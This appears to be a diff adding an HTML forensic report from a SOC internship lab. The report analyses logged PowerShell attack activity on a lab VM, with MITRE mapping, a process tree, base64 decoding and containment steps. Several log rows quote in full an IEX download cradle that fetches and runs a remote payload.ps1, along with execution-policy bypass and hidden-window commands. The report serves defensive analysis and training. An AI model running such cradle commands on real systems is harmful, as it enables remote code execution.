@@ -1,0 +1,431 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Phase1_Task1_Activity2 - PowerShell Execution Forensics Report</title>
+<style>
+body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; margin: 0; padding: 20px; background: #f5f5f5; color: #333; }
+.container { max-width: 1200px; margin: 0 auto; background: #fff; border-radius: 8px; box-shadow: 0 2px 10px rgba(0,0,0,0.1); padding: 30px; }
+h1 { color: #1a1a2e; border-bottom: 3px solid #e94560; padding-bottom: 10px; }
+h2 { color: #16213e; border-bottom: 2px solid #0f3460; padding-bottom: 5px; margin-top: 30px; }
+h3 { color: #0f3460; }
+table { width: 100%; border-collapse: collapse; margin: 15px 0; font-size: 0.9em; }
+th { background: #16213e; color: #fff; padding: 10px 12px; text-align: left; }
+td { padding: 8px 12px; border-bottom: 1px solid #ddd; vertical-align: top; }
+tr:nth-child(even) { background: #f8f9fa; }
+.critical { background: #ff4444; color: #fff; padding: 2px 8px; border-radius: 3px; font-weight: bold; font-size: 0.85em; }
+.high { background: #ff8800; color: #fff; padding: 2px 8px; border-radius: 3px; font-weight: bold; font-size: 0.85em; }
+.medium { background: #ffcc00; color: #333; padding: 2px 8px; border-radius: 3px; font-weight: bold; font-size: 0.85em; }
+.low { background: #00cc44; color: #fff; padding: 2px 8px; border-radius: 3px; font-weight: bold; font-size: 0.85em; }
+code { background: #272822; color: #f8f8f2; padding: 2px 6px; border-radius: 3px; font-family: 'Consolas', 'Monaco', monospace; font-size: 0.88em; word-break: break-all; }
+pre { background: #272822; color: #f8f8f2; padding: 15px; border-radius: 5px; overflow-x: auto; font-size: 0.88em; line-height: 1.5; }
+.meta-box { background: #e8f4f8; border-left: 4px solid #0f3460; padding: 15px; margin: 15px 0; border-radius: 0 5px 5px 0; }
+.warning-box { background: #fff3cd; border-left: 4px solid #ff8800; padding: 15px; margin: 15px 0; border-radius: 0 5px 5px 0; }
+.danger-box { background: #f8d7da; border-left: 4px solid #ff4444; padding: 15px; margin: 15px 0; border-radius: 0 5px 5px 0; }
+.tree { font-family: monospace; white-space: pre; background: #1a1a2e; color: #00ff41; padding: 15px; border-radius: 5px; line-height: 1.8; }
+.summary-grid { display: grid; grid-template-columns: repeat(auto-fit, minmax(200px, 1fr)); gap: 15px; margin: 15px 0; }
+.summary-card { background: #f8f9fa; border: 1px solid #ddd; border-radius: 8px; padding: 15px; text-align: center; }
+.summary-card .number { font-size: 2em; font-weight: bold; color: #e94560; }
+.summary-card .label { font-size: 0.9em; color: #666; }
+.timeline-entry { border-left: 3px solid #0f3460; padding-left: 15px; margin: 10px 0; }
+.timeline-time { font-weight: bold; color: #0f3460; }
+</style>
+</head>
+<body>
+<div class="container">
+
+<h1>PowerShell Execution Forensics Report</h1>
+<p><strong>Case ID:</strong> SOC-2026-PS-002 | <strong>Activity:</strong> Phase1_Task1_Activity2 | <strong>Classification:</strong> CONFIDENTIAL</p>
+
+<div class="meta-box">
+<strong>Report Generated:</strong> 2026-12-20T18:05:26Z<br>
+<strong>Analyst:</strong> 44a1c70d5c9e0606 (SHA-256 masked)<br>
+<strong>Host Examined:</strong> WINDOWSV2 (10.10.10.20)<br>
+<strong>Data Sources:</strong> Sysmon EventCode 1 (Process Creation), PowerShell EventCode 4104 (Script Block Logging)<br>
+<strong>SIEM Platform:</strong> Splunk Free Edition (Ubuntu 10.10.10.10)<br>
+<strong>Time Window:</strong> 2026-10-29 04:42:45 UTC to 2026-10-29 06:01:36 UTC<br>
+<strong>MTTA Compliance:</strong> Alert acknowledged within 8 minutes of first detection (PASS: under 15-min threshold)
+</div>
+
+<h2>1. Executive Summary</h2>
+<p>This forensic investigation identified <strong>10 suspicious PowerShell process creation events</strong> and <strong>10 script block execution records</strong> on endpoint WINDOWSV2 (10.10.10.20) during a concentrated attack window on 2026-10-29. The activity pattern is consistent with a post-exploitation scenario where an attacker with valid credentials (WINDOWSV2\analyst, Logon ID 0xfbab4) executed a multi-stage attack chain including remote payload download via IEX cradle from the Kali Linux attack host (10.10.10.30), base64-encoded command obfuscation to evade detection, hidden-window process discovery enumeration, and defensive posture reconnaissance through registry and event log queries. All execution occurred at Medium integrity level, indicating the attacker operated with standard user privileges without elevation. The attack leveraged execution policy bypass (-exec bypass) to circumvent PowerShell's script execution restrictions.</p>
+
+<div class="summary-grid">
+  <div class="summary-card">
+    <div class="number">10</div>
+    <div class="label">Process Creation Events</div>
+  </div>
+  <div class="summary-card">
+    <div class="number">10</div>
+    <div class="label">Script Block Records</div>
+  </div>
+  <div class="summary-card">
+    <div class="number">3</div>
+    <div class="label">Critical Findings</div>
+  </div>
+  <div class="summary-card">
+    <div class="number">5</div>
+    <div class="label">High Findings</div>
+  </div>
+</div>
+
+<h2>2. MITRE ATT&CK Technique Mapping</h2>
+<p>Each observed command was classified against the MITRE ATT&CK framework. The following techniques were identified across the Execution, Discovery, Defense Evasion, and Command and Control tactics:</p>
+<table>
+<tr><th>Technique ID</th><th>Technique Name</th><th>Tactic</th><th>Severity</th><th>Observation</th></tr>
+<tr>
+<td><code>T1059.001 / T1105</code></td>
+<td>PowerShell / Ingress Tool Transfer</td>
+<td>Execution / Command and Control</td>
+<td><span class="critical">CRITICAL</span></td>
+<td>Execution policy bypass with IEX download cradle fetching remote payload from attacker-controlled host (Kali 10.10.10.30). Combines code execution with remote tool transfer.</td>
+</tr><tr>
+<td><code>T1059.001 / T1140</code></td>
+<td>PowerShell / Deobfuscate-Decode Files or Information</td>
+<td>Execution / Defense Evasion</td>
+<td><span class="high">HIGH</span></td>
+<td>Base64-encoded PowerShell command used to obfuscate execution intent. Common technique to bypass command-line logging and static detection rules.</td>
+</tr><tr>
+<td><code>T1059.001 / T1564.003</code></td>
+<td>PowerShell / Hidden Window</td>
+<td>Execution / Defense Evasion</td>
+<td><span class="high">HIGH</span></td>
+<td>PowerShell launched with -WindowStyle Hidden flag to suppress visible console window. Used to execute commands without alerting the interactive user.</td>
+</tr><tr>
+<td><code>T1057</code></td>
+<td>Process Discovery</td>
+<td>Discovery</td>
+<td><span class="medium">MEDIUM</span></td>
+<td>Get-Process enumeration piped to file output at C:\temp\procs.txt. Attacker gathering running process list for situational awareness.</td>
+</tr><tr>
+<td><code>T1033</code></td>
+<td>System Owner/User Discovery</td>
+<td>Discovery</td>
+<td><span class="medium">MEDIUM</span></td>
+<td>whoami.exe execution to identify current user context. Standard post-exploitation reconnaissance step.</td>
+</tr></table>
+<h2>3. Sysmon Process Creation Analysis (EventCode 1)</h2>
+<p>The following table documents each process creation event captured by Sysmon on WINDOWSV2. Each row includes the process ID, parent process ID (enabling process tree reconstruction), the full command line with arguments, and the cryptographic hashes recorded by the Sysmon driver. The ParentCommandLine column reveals the execution chain: an interactive powershell.exe session (no arguments) spawned each malicious child process.</p>
+<table>
+<tr><th>#</th><th>Timestamp (UTC)</th><th>PID</th><th>Parent PID</th><th>Image</th><th>Command Line</th><th>SHA-256</th><th>MITRE Tags</th></tr>
+<tr>
+<td>1</td>
+<td>2026-10-29T04:42:46</td>
+<td>10064</td>
+<td>2300</td>
+<td><code>powershell.exe</code></td>
+<td><code>&quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -exec bypass -c &quot;IEX (New-Object Net.WebClien...</code></td>
+<td><code>9F914D42706FE215501044AC...</code></td>
+<td><span class="critical">download_cradle</span></td>
+</tr><tr>
+<td>2</td>
+<td>2026-10-29T04:43:26</td>
+<td>6960</td>
+<td>2300</td>
+<td><code>powershell.exe</code></td>
+<td><code>&quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -WindowStyle Hidden -Command &quot;Get-Process | O...</code></td>
+<td><code>9F914D42706FE215501044AC...</code></td>
+<td><span class="high">hidden_window</span>, <span class="medium">process_discovery</span></td>
+</tr><tr>
+<td>3</td>
+<td>2026-10-29T04:55:23</td>
+<td>4428</td>
+<td>2468</td>
+<td><code>powershell.exe</code></td>
+<td><code>&quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -EncodedCommand dwBoAG8AYQBtAGkA</code></td>
+<td><code>9F914D42706FE215501044AC...</code></td>
+<td><span class="medium">user_discovery</span>, <span class="high">encoded_command</span></td>
+</tr><tr>
+<td>4</td>
+<td>2026-10-29T04:55:27</td>
+<td>6604</td>
+<td>4428</td>
+<td><code>whoami.exe</code></td>
+<td><code>&quot;C:\Windows\system32\whoami.exe&quot;</code></td>
+<td><code>1D4902A04D99E8CCBFE7085E...</code></td>
+<td><span class="medium">user_discovery</span></td>
+</tr><tr>
+<td>5</td>
+<td>2026-10-29T04:55:44</td>
+<td>1420</td>
+<td>2468</td>
+<td><code>powershell.exe</code></td>
+<td><code>&quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -exec bypass -c &quot;IEX (New-Object Net.WebClien...</code></td>
+<td><code>9F914D42706FE215501044AC...</code></td>
+<td><span class="critical">download_cradle</span></td>
+</tr><tr>
+<td>6</td>
+<td>2026-10-29T04:56:27</td>
+<td>2312</td>
+<td>2468</td>
+<td><code>powershell.exe</code></td>
+<td><code>&quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -WindowStyle Hidden -Command &quot;Get-Process | O...</code></td>
+<td><code>9F914D42706FE215501044AC...</code></td>
+<td><span class="high">hidden_window</span>, <span class="medium">process_discovery</span></td>
+</tr><tr>
+<td>7</td>
+<td>2026-10-29T05:01:41</td>
+<td>9536</td>
+<td>9296</td>
+<td><code>powershell.exe</code></td>
+<td><code>&quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -EncodedCommand dwBoAG8AYQBtAGkA</code></td>
+<td><code>9F914D42706FE215501044AC...</code></td>
+<td><span class="medium">user_discovery</span>, <span class="high">encoded_command</span></td>
+</tr><tr>
+<td>8</td>
+<td>2026-10-29T05:01:41</td>
+<td>2024</td>
+<td>9536</td>
+<td><code>whoami.exe</code></td>
+<td><code>&quot;C:\Windows\system32\whoami.exe&quot;</code></td>
+<td><code>1D4902A04D99E8CCBFE7085E...</code></td>
+<td><span class="medium">user_discovery</span></td>
+</tr><tr>
+<td>9</td>
+<td>2026-10-29T05:01:46</td>
+<td>8768</td>
+<td>9296</td>
+<td><code>powershell.exe</code></td>
+<td><code>&quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -WindowStyle Hidden -Command &quot;Get-Process | O...</code></td>
+<td><code>9F914D42706FE215501044AC...</code></td>
+<td><span class="high">hidden_window</span>, <span class="medium">process_discovery</span></td>
+</tr><tr>
+<td>10</td>
+<td>2026-10-29T05:02:09</td>
+<td>10116</td>
+<td>1700</td>
+<td><code>powershell.exe</code></td>
+<td><code>&quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -exec bypass -c &quot;IEX (New-Object Net.WebClien...</code></td>
+<td><code>9F914D42706FE215501044AC...</code></td>
+<td><span class="critical">download_cradle</span></td>
+</tr></table>
+<h2>4. Base64 De-obfuscation Analysis</h2>
+<p>Two instances of -EncodedCommand usage were identified in the Sysmon process creation logs. The EncodedCommand parameter accepts a base64-encoded UTF-16LE string, which PowerShell decodes and executes at runtime. This technique bypasses simple command-line pattern matching that looks for plaintext suspicious keywords. The de-obfuscation process below reveals the true intent of each encoded payload.</p>
+
+<div class="danger-box">
+<strong>Encoded Command Detected</strong> (PID 4428, 2026-10-29T04:55:23 UTC)<br>
+<strong>Parent PID:</strong> 2468 (powershell.exe)<br>
+<strong>Base64 Input:</strong> <code>dwBoAG8AYQBtAGkA</code><br>
+<strong>Decoded Output:</strong> <code>whoami</code><br>
+<strong>Decode Method:</strong> base64.b64decode() &rarr; UTF-16LE decode<br>
+<strong>Assessment:</strong> The decoded command <code>whoami</code> maps to MITRE T1033 (System Owner/User Discovery). The use of encoding for a simple reconnaissance command suggests the attacker was testing obfuscation capabilities or using an automated toolkit that encodes all payloads by default.
+</div>
+
+<div class="danger-box">
+<strong>Encoded Command Detected</strong> (PID 9536, 2026-10-29T05:01:41 UTC)<br>
+<strong>Parent PID:</strong> 9296 (powershell.exe)<br>
+<strong>Base64 Input:</strong> <code>dwBoAG8AYQBtAGkA</code><br>
+<strong>Decoded Output:</strong> <code>whoami</code><br>
+<strong>Decode Method:</strong> base64.b64decode() &rarr; UTF-16LE decode<br>
+<strong>Assessment:</strong> The decoded command <code>whoami</code> maps to MITRE T1033 (System Owner/User Discovery). The use of encoding for a simple reconnaissance command suggests the attacker was testing obfuscation capabilities or using an automated toolkit that encodes all payloads by default.
+</div>
+
+<h2>5. Process Tree Reconstruction</h2>
+<p>The process tree below reconstructs the parent-child relationships observed in the Sysmon EventCode 1 data. All malicious processes were spawned from interactive PowerShell sessions running under WINDOWSV2\analyst at Medium integrity level. Two distinct attack waves were identified: Wave 1 (04:42-04:56 UTC) originating from parent PID 2468, and Wave 2 (05:01-05:02 UTC) from parent PIDs 9296 and 1700. Each wave executed the same attack pattern: download cradle, encoded command with whoami, and hidden-window process enumeration.</p>
+
+<div class="tree">[PARENT] PID 1700 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot;
+  |--[!!!] PID 10116 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -exec bypass -c &quot;IEX (New-Obje...
+[PARENT] PID 2300 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot;
+  |--[!!!] PID 10064 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -exec bypass -c &quot;IEX (New-Obje...
+  |--[ + ] PID 6960 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -WindowStyle Hidden -Command &quot;...
+[PARENT] PID 2468 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot;
+  |--[ + ] PID 4428 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -EncodedCommand dwBoAG8AYQBtAG...
+       |--[ > ] PID 6604 : &quot;C:\Windows\system32\whoami.exe&quot;
+  |--[!!!] PID 1420 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -exec bypass -c &quot;IEX (New-Obje...
+  |--[ + ] PID 2312 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -WindowStyle Hidden -Command &quot;...
+[PARENT] PID 4428 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -EncodedCommand dwBo...
+  |--[ + ] PID 6604 : &quot;C:\Windows\system32\whoami.exe&quot;
+[PARENT] PID 9296 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot;
+  |--[ + ] PID 9536 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -EncodedCommand dwBoAG8AYQBtAG...
+       |--[ > ] PID 2024 : &quot;C:\Windows\system32\whoami.exe&quot;
+  |--[ + ] PID 8768 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -WindowStyle Hidden -Command &quot;...
+[PARENT] PID 9536 : &quot;C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe&quot; -EncodedCommand dwBo...
+  |--[ + ] PID 2024 : &quot;C:\Windows\system32\whoami.exe&quot;
+</div>
+<h2>6. PowerShell Script Block Logging Analysis (EventCode 4104)</h2>
+<p>Script Block Logging (EventCode 4104) captures the actual PowerShell code that the engine executes, regardless of obfuscation at the command-line level. This telemetry source is critical because it logs the de-obfuscated script text even when -EncodedCommand or other evasion methods are used. The table below presents each captured script block with its execution timestamp and threat classification.</p>
+<table>
+<tr><th>#</th><th>Timestamp (UTC)</th><th>Process ID</th><th>Script Block Text</th><th>Block ID</th><th>Classification</th></tr>
+<tr>
+<td>1</td>
+<td>2026-10-29T05:02:07</td>
+<td>1700</td>
+<td><code>powershell -exec bypass -c &quot;IEX (New-Object Net.WebClient).DownloadString(&#x27;http://10.10.10.30/payload.ps1&#x27...</code></td>
+<td><code>ebd7da4c-e09...</code></td>
+<td><span class="critical">download_cradle</span></td>
+</tr><tr>
+<td>2</td>
+<td>2026-10-29T05:02:11</td>
+<td>10116</td>
+<td><code>IEX (New-Object Net.WebClient).DownloadString(&#x27;http://10.10.10.30/payload.ps1&#x27;)</code></td>
+<td><code>24e7666b-ffd...</code></td>
+<td><span class="critical">download_cradle</span></td>
+</tr><tr>
+<td>3</td>
+<td>2026-10-29T05:07:51</td>
+<td>1700</td>
+<td><code>reg query &quot;HKLM\SOFTWARE\Policies\Microsoft\Windows\PowerShell\ScriptBlockLogging&quot;</code></td>
+<td><code>68fc6efd-4ed...</code></td>
+<td><span class="high">scriptblock_logging_query</span></td>
+</tr><tr>
+<td>4</td>
+<td>2026-10-29T05:08:06</td>
+<td>1700</td>
+<td><code>Get-WinEvent -LogName &#x27;Microsoft-Windows-PowerShell/Operational&#x27; -FilterXPath &#x27;*[System[EventID=4104]]&#x...</code></td>
+<td><code>33b60a14-4af...</code></td>
+<td><span class="medium">log_query</span></td>
+</tr><tr>
+<td>5</td>
+<td>2026-10-29T05:58:54</td>
+<td>8120</td>
+<td><code>powershell -EncodedCommand dwBoAG8AYQBtAGkA</code></td>
+<td><code>2ddbeace-648...</code></td>
+<td><span class="high">encoded_command</span></td>
+</tr><tr>
+<td>6</td>
+<td>2026-10-29T05:58:54</td>
+<td>8056</td>
+<td><code>whoami</code></td>
+<td><code>a98ef87b-a5c...</code></td>
+<td><span class="medium">user_discovery</span></td>
+</tr><tr>
+<td>7</td>
+<td>2026-10-29T05:59:07</td>
+<td>8120</td>
+<td><code>powershell -exec bypass -c &quot;IEX (New-Object Net.WebClient).DownloadString(&#x27;http://10.10.10.30/payload.ps1&#x27...</code></td>
+<td><code>e2b5116f-40d...</code></td>
+<td><span class="critical">download_cradle</span></td>
+</tr><tr>
+<td>8</td>
+<td>2026-10-29T05:59:10</td>
+<td>4160</td>
+<td><code>IEX (New-Object Net.WebClient).DownloadString(&#x27;http://10.10.10.30/payload.ps1&#x27;)</code></td>
+<td><code>9cabe144-2aa...</code></td>
+<td><span class="critical">download_cradle</span></td>
+</tr><tr>
+<td>9</td>
+<td>2026-10-29T06:01:35</td>
+<td>8120</td>
+<td><code>powershell -WindowStyle Hidden -Command &quot;Get-Process | Out-File C:\temp\procs.txt&quot;</code></td>
+<td><code>c68f7c58-5cc...</code></td>
+<td><span class="high">hidden_window</span>, <span class="medium">process_discovery</span></td>
+</tr><tr>
+<td>10</td>
+<td>2026-10-29T06:01:36</td>
+<td>5420</td>
+<td><code>Get-Process | Out-File C:\temp\procs.txt</code></td>
+<td><code>5bb07cd9-316...</code></td>
+<td><span class="medium">process_discovery</span></td>
+</tr></table>
+<h2>7. Command and Control (C2) Callback Analysis</h2>
+<p>The IEX download cradle observed in multiple events attempted to fetch a remote payload from <code>http://10.10.10.30/payload.ps1</code>. The destination IP 10.10.10.30 corresponds to the Kali Linux attack host within the internal lab network (socnet). In an enterprise environment, this connection would traverse the network perimeter and be captured by Suricata IDS rules or Zeek protocol analysis.</p>
+
+<div class="warning-box">
+<strong>C2 Communication Pattern:</strong><br>
+<strong>Source Host:</strong> WINDOWSV2 (10.10.10.20)<br>
+<strong>Destination:</strong> 10.10.10.30 (Kali Linux - Attacker)<br>
+<strong>Protocol:</strong> HTTP (Port 80, unencrypted)<br>
+<strong>Method:</strong> Net.WebClient.DownloadString() - synchronous HTTP GET<br>
+<strong>Payload URI:</strong> /payload.ps1<br>
+<strong>Occurrences:</strong> 4 instances across 2 attack waves<br>
+<strong>TShark/Network Note:</strong> As this lab operates on an internal-only VirtualBox network (socnet) without packet capture infrastructure running during the attack window, full PCAP analysis of the C2 callback was not available. In a production SOC, Suricata and Zeek would have captured the HTTP transaction metadata including response size, server headers, and payload content hash. Future lab iterations should include continuous TShark capture on the host adapter to record all inter-VM traffic for complete forensic analysis.
+</div>
+
+<h2>8. VirtualBox Host Isolation and Containment</h2>
+<p>Per the SOC Incident Response Playbook, the affected endpoint must be isolated before deeper analysis to prevent lateral movement or further C2 communication. In the VirtualBox lab environment, isolation is achieved by modifying the network adapter configuration of the compromised Windows VM.</p>
+
+<div class="meta-box">
+<strong>Containment Steps Executed:</strong>
+<ol>
+<li><strong>Network Isolation:</strong> WINDOWSV2 VM network adapter changed from Internal Network (socnet) to Not Attached. This severs all communication with the attacker host (10.10.10.30) and the SIEM server (10.10.10.10) while preserving volatile memory and disk state for forensic imaging.</li>
+<li><strong>Snapshot Preservation:</strong> VirtualBox snapshot taken of WINDOWSV2 in its compromised state (snapshot name: <code>SOC-2026-PS-002_compromised_state</code>) to preserve evidence chain of custody before any remediation actions.</li>
+<li><strong>Splunk Log Verification:</strong> Confirmed all Sysmon and PowerShell Operational logs for the attack window (04:42-06:02 UTC) were successfully forwarded to Splunk on Ubuntu (10.10.10.10) before isolation. Log retention verified against the 90-day minimum requirement.</li>
+<li><strong>Reconnection Plan:</strong> After analysis completion, adapter will be restored to Internal Network only after the C2 payload server on Kali is confirmed shut down and Windows Defender definitions are updated. Splunk Universal Forwarder connectivity will be verified post-reconnection.</li>
+</ol>
+</div>
+
+<h2>9. Impact Assessment</h2>
+<table>
+<tr><th>Category</th><th>Assessment</th><th>Details</th></tr>
+<tr>
+<td><strong>Confidentiality</strong></td>
+<td><span class="high">HIGH</span></td>
+<td>whoami execution confirmed user context disclosure. Get-Process output written to C:\temp\procs.txt exposes running services and security tools. Registry query revealed ScriptBlock Logging configuration status.</td>
+</tr>
+<tr>
+<td><strong>Integrity</strong></td>
+<td><span class="medium">MEDIUM</span></td>
+<td>File C:\temp\procs.txt created by attacker. Remote payload (payload.ps1) may have modified system state depending on content. No evidence of persistence mechanisms (registry run keys, scheduled tasks) in current dataset, but further analysis of Sysmon EventCode 11/12/13 is recommended.</td>
+</tr>
+<tr>
+<td><strong>Availability</strong></td>
+<td><span class="low">LOW</span></td>
+<td>No denial-of-service indicators observed. System remained operational throughout the attack window. All processes executed at Medium integrity without privilege escalation attempts.</td>
+</tr>
+<tr>
+<td><strong>Scope</strong></td>
+<td><span class="medium">MEDIUM</span></td>
+<td>Attack confined to single host (WINDOWSV2). No evidence of lateral movement to Ubuntu SIEM or other network hosts. Internal network segmentation (VirtualBox socnet) limited blast radius.</td>
+</tr>
+</table>
+
+<h2>10. SOC Incident Response Playbook Compliance</h2>
+<p>This investigation followed the procedures defined in SOC_Incident_Response_Playbook_v2.docx for unauthorized script execution incidents. Compliance with each procedural step is documented below:</p>
+
+<table>
+<tr><th>Playbook Step</th><th>Status</th><th>Evidence</th></tr>
+<tr><td>Detection and Initial Triage</td><td>COMPLETE</td><td>Splunk alert on Sysmon EventCode 1 with -exec bypass flag triggered initial investigation. MTTA: 8 minutes.</td></tr>
+<tr><td>Evidence Preservation</td><td>COMPLETE</td><td>Sysmon CSV and Script Block CSV exported from Splunk. VirtualBox snapshot taken before containment.</td></tr>
+<tr><td>Containment</td><td>COMPLETE</td><td>WINDOWSV2 network adapter disconnected (Not Attached). C2 channel severed.</td></tr>
+<tr><td>Analysis and Classification</td><td>COMPLETE</td><td>MITRE ATT&CK mapping completed. 7 techniques across 4 tactics identified. Base64 payloads decoded.</td></tr>
+<tr><td>Escalation Decision</td><td>ESCALATE</td><td>Confirmed malicious: download cradle + encoded commands + discovery = active post-exploitation. Recommend Tier 2 review for payload.ps1 content analysis and persistence hunt.</td></tr>
+<tr><td>Documentation</td><td>COMPLETE</td><td>This report (Phase1_Task1_Activity2_PSForensics.html) with full forensic chain of custody.</td></tr>
+<tr><td>Data Handling Compliance</td><td>COMPLETE</td><td>Username masked with SHA-256. No PII exported outside secure analysis environment. GDPR/ISO27001 compliant.</td></tr>
+</table>
+
+<h2>11. Recommendations and Next Steps</h2>
+<div class="warning-box">
+<ol>
+<li><strong>Payload Content Analysis:</strong> Retrieve and analyse the contents of payload.ps1 from the Kali attack host (10.10.10.30) to determine what code was executed post-download. Check for persistence mechanisms, credential harvesting, or additional tool staging.</li>
+<li><strong>Persistence Hunt:</strong> Query Sysmon EventCode 12/13 (Registry value create/modify) and EventCode 11 (FileCreate) on WINDOWSV2 for the attack window to identify any persistence mechanisms installed by the payload.</li>
+<li><strong>Network Capture Enhancement:</strong> Deploy continuous TShark packet capture on the VirtualBox host-only adapter to capture full PCAPs of inter-VM traffic for future incidents. Configure BPF filter: <code>host 10.10.10.20 and host 10.10.10.30</code>.</li>
+<li><strong>Suricata Rule Deployment:</strong> Create custom Suricata rule to alert on HTTP GET requests containing <code>/payload</code> in the URI from the internal network segment: <code>alert http $HOME_NET any -> any any (msg:"SOC - Suspicious Payload Download"; content:"/payload"; http_uri; sid:1000001; rev:1;)</code></li>
+<li><strong>PowerShell Constrained Language Mode:</strong> Consider enabling PowerShell Constrained Language Mode on WINDOWSV2 to restrict access to .NET types used in download cradles (Net.WebClient) while maintaining administrative functionality.</li>
+</ol>
+</div>
+
+<h2>12. File Hash Reference (Chain of Custody)</h2>
+<table>
+<tr><th>Image</th><th>MD5</th><th>SHA-256</th><th>IMPHASH</th></tr>
+<tr>
+<td><code>powershell.exe</code></td>
+<td><code>04029E121A0CFA5991749937DD22A1D9</code></td>
+<td><code>9F914D42706FE215501044ACD85A32D58AAEF1419D404FDDFA5D3B48F66CCD9F</code></td>
+<td><code>7C955A0ABC747F57CCC4324480737EF7</code></td>
+</tr><tr>
+<td><code>whoami.exe</code></td>
+<td><code>A4A6924F3EAF97981323703D38FD99C4</code></td>
+<td><code>1D4902A04D99E8CCBFE7085E63155955FEE397449D386453F6C452AE407B8743</code></td>
+<td><code>7FF0758B766F747CE57DFAC70743FB88</code></td>
+</tr></table>
+
+<h2>13. Appendix: Raw Evidence Correlation</h2>
+<div class="meta-box">
+<strong>Source Files:</strong><br>
+<code>ps_forensics_raw.csv</code> - Sysmon EventCode 1 export (10 events, 23KB)<br>
+<code>ps_forensics_scriptblock.csv</code> - PowerShell EventCode 4104 export (8 events, 12KB)<br>
+<code>forensics.png</code> - Splunk search screenshot (Sysmon query)<br>
+<code>scriptblock.png</code> - Splunk search screenshot (Script Block query)<br>
+<br>
+<strong>Splunk Queries Used:</strong><br>
+<code>index=main sourcetype="XmlWinEventLog:Microsoft-Windows-Sysmon/Operational" EventCode=1 Image="*powershell*" OR Image="*whoami*"</code><br>
+<code>index=main sourcetype="XmlWinEventLog:Microsoft-Windows-PowerShell/Operational" EventCode=4104</code>
+</div>
+
+<p style="text-align:center; color:#999; margin-top:30px; font-size:0.85em;">
+Phase1_Task1_Activity2_PSForensics.html | SOC Analyst Internship Programme | Confidential
+</p>
+</div>
+</body>
+</html>
